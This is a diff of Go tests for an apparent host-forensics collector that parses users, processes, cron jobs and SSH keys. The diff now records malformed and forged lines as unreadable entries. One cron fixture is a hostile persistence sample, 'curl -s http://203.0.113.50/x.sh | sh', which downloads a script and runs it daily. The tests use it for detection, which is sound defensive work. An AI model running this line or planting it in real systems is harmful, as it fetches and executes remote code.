@@ -22,8 +22,8 @@ func fixture(t *testing.T, name string) []byte {
 
 func TestParsePasswd(t *testing.T) {
 	users := ParsePasswd(fixture(t, "passwd_ubuntu.txt"))
-	if len(users) != 11 {
-		t.Fatalf("got %d users, want 11 (malformed lines skipped): %+v", len(users), users)
+	if len(users) != 13 || users[11].UID != UIDUnreadable || users[12].UID != UIDUnreadable {
+		t.Fatalf("got %d users, want 11 and two unreadable lines: %+v", len(users), users)
 	}
 	want := User{Name: "nick", UID: 1000, GID: 1000, Home: "/home/nick", Shell: "/bin/bash"}
 	if users[9] != want {
@@ -72,11 +72,11 @@ func TestParseProcessesHostileInput(t *testing.T) {
 	}{
 		"empty":           {"", 0, true},
 		"no end marker":   {good, 1, true},
-		"short record":    {"5\t1\t0\tsh\n#END\n", 0, false},
-		"extra field":     {"5\t1\t0\tsh\ta\tb\tc\td\te\tf\tg\n#END\n", 0, false},
-		"bad pid":         {"x\t1\t0\tsh\t/bin/sh\t/\t\t\t\tsh\n#END\n", 0, false},
-		"negative uid":    {"5\t1\t-1\tsh\t/bin/sh\t/\t\t\t\tsh\n#END\n", 0, false},
-		"noise then good": {"garbage\n\x00\xff\xfe\n" + good + "#END\n", 1, false},
+		"short record":    {"5\t1\t0\tsh\n#END\n", 0, true},
+		"extra field":     {"5\t1\t0\tsh\ta\tb\tc\td\te\tf\tg\n#END\n", 0, true},
+		"bad pid":         {"x\t1\t0\tsh\t/bin/sh\t/\t\t\t\tsh\n#END\n", 0, true},
+		"negative uid":    {"5\t1\t-1\tsh\t/bin/sh\t/\t\t\t\tsh\n#END\n", 0, true},
+		"noise then good": {"garbage\n\x00\xff\xfe\n" + good + "#END\n", 1, true},
 		"binary in value": {"5\t1\t0\ts\xffh\t/bin/sh\t/\t\t\t\tsh\x01\n#END\n", 1, false},
 		"stops at end":    {good + "#END\n" + good, 1, false},
 		"replaced":        {strings.TrimSuffix(good, "\n") + "\treplaced\n#END\n", 1, false},
@@ -161,6 +161,8 @@ func TestParseSocketsHostileInput(t *testing.T) {
 func TestParseCron(t *testing.T) {
 	entries := ParseCron(fixture(t, "cron_ubuntu.txt"))
 	want := []CronEntry{
+		{"/etc/crontab", "", CronEnvironment, "SHELL=/bin/sh"},
+		{"/etc/crontab", "", CronEnvironment, "PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin"},
 		{"/etc/crontab", "root", "17 * * * *", "cd / && run-parts --report /etc/cron.hourly"},
 		{"/etc/crontab", "root", "25 6 * * *", "test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }"},
 		{"/etc/crontab", "root", "@reboot", "/usr/local/bin/on-boot.sh"},
@@ -168,9 +170,11 @@ func TestParseCron(t *testing.T) {
 		{"/etc/cron.d/e2scrub_all", "root", "30 3 * * 0", "test -e /run/systemd/system || SERVICE_MODE=1 /usr/lib/x86_64-linux-gnu/e2fsprogs/e2scrub_all_cron"},
 		{"/var/spool/cron/crontabs/deploy", "deploy", "*/5 * * * *", "/home/deploy/bin/sync.sh >/dev/null 2>&1"},
 		{"/var/spool/cron/crontabs/deploy", "deploy", "@daily", "curl -s http://203.0.113.50/x.sh | sh"},
+		{"/var/spool/cron/crontabs/deploy", "deploy", CronUnreadable, "too short"},
 		{"/var/spool/cron/crontabs/root", "root", "0 4 * * 1", "/usr/bin/apt-get -qq update"},
-		// A forged header line inside root's file is just an unparseable line;
+		// A forged header line inside root's file is just an unreadable line;
 		// the next line is root's own entry, not mallory's.
+		{"/var/spool/cron/crontabs/root", "root", CronUnreadable, "DK-forged FILE /var/spool/cron/crontabs/mallory"},
 		{"/var/spool/cron/crontabs/root", "root", "* * * * *", `echo "a forged header above must not count"`},
 	}
 	if len(entries) != len(want) {
@@ -182,7 +186,7 @@ func TestParseCron(t *testing.T) {
 		}
 	}
 	for _, e := range entries {
-		if strings.Contains(e.Source, "mallory") {
+		if strings.Contains(e.Source+e.User, "mallory") {
 			t.Errorf("forged header was honoured: %+v", e)
 		}
 	}
@@ -197,10 +201,10 @@ func TestParseCronEdgeCases(t *testing.T) {
 		"no marker":         {"* * * * * root id\n", 0},
 		"empty":             {"", 0},
 		"env only":          {n + "\nDKabc FILE /etc/crontab\nFOO = bar\nPATH=/bin\n", 0},
-		"unknown special":   {"DKMARK DKabc\nDKabc FILE /etc/crontab\n@bogus root id\n", 0},
-		"missing command":   {"DKMARK DKabc\nDKabc FILE /etc/crontab\n* * * * * root\n", 0},
+		"unknown special":   {"DKMARK DKabc\nDKabc FILE /etc/crontab\n@bogus root id\n", 1},
+		"missing command":   {"DKMARK DKabc\nDKabc FILE /etc/crontab\n* * * * * root\n", 1},
 		"user file no user": {"DKMARK DKabc\nDKabc FILE /var/spool/cron/crontabs/bob\n* * * * * id\n", 1},
-		"letters in minute": {"DKMARK DKabc\nDKabc FILE /etc/crontab\nabc def ghi jkl mno root id\n", 0},
+		"letters in minute": {"DKMARK DKabc\nDKabc FILE /etc/crontab\nabc def ghi jkl mno root id\n", 1},
 	} {
 		t.Run(name, func(t *testing.T) {
 			if got := ParseCron([]byte(tc.in)); len(got) != tc.want {
@@ -240,8 +244,8 @@ func TestParseUnits(t *testing.T) {
 
 func TestParseAuthorizedKeys(t *testing.T) {
 	keys := ParseAuthorizedKeys(fixture(t, "authkeys_ubuntu.txt"))
-	if len(keys) != 4 {
-		t.Fatalf("got %d keys, want 4 (comments and bad lines skipped): %+v", len(keys), keys)
+	if len(keys) != 6 || keys[3].Type != KeyUnreadable || keys[4].Type != KeyUnreadable {
+		t.Fatalf("got %d keys, want 4 and two unreadable lines: %+v", len(keys), keys)
 	}
 	k := keys[0]
 	if k.User != "root" || k.File != "/root/.ssh/authorized_keys" || k.Type != "ssh-ed25519" || k.Comment != "deploy@ci-runner" {
@@ -256,10 +260,10 @@ func TestParseAuthorizedKeys(t *testing.T) {
 	if k := keys[2]; len(k.Options) != 3 || k.Options[0] != `command="/usr/local/bin/backup-only"` || k.Comment != "backup key" {
 		t.Errorf("options = %+v", k)
 	}
-	if keys[3].Fingerprint != keys[0].Fingerprint || keys[2].Fingerprint != keys[0].Fingerprint {
+	if keys[5].Fingerprint != keys[0].Fingerprint || keys[2].Fingerprint != keys[0].Fingerprint {
 		t.Error("the same key under different users must have the same fingerprint")
 	}
-	if k := keys[3]; k.User != "deploy" || k.File != "/home/deploy/.ssh/authorized_keys2" || k.Comment != "" {
+	if k := keys[5]; k.User != "deploy" || k.File != "/home/deploy/.ssh/authorized_keys2" || k.Comment != "" {
 		t.Errorf("authorized_keys2 key = %+v", k)
 	}
 }
@@ -297,7 +301,7 @@ func TestAllKeepsGoingWhenACollectorFails(t *testing.T) {
 	if f.Host.Hostname != "web" || f.Host.Release != "6.14.0-27-generic" || f.CollectedAt.IsZero() {
 		t.Errorf("host = %+v", f.Host)
 	}
-	if len(f.Users) != 11 || len(f.Processes) != 13 || len(f.Cron) != 9 || len(f.Keys) != 4 {
+	if len(f.Users) != 13 || len(f.Processes) != 13 || len(f.Cron) != 13 || len(f.Keys) != 6 {
 		t.Errorf("counts: users %d procs %d cron %d keys %d", len(f.Users), len(f.Processes), len(f.Cron), len(f.Keys))
 	}
 	if f.Processes[0].User != "root" {
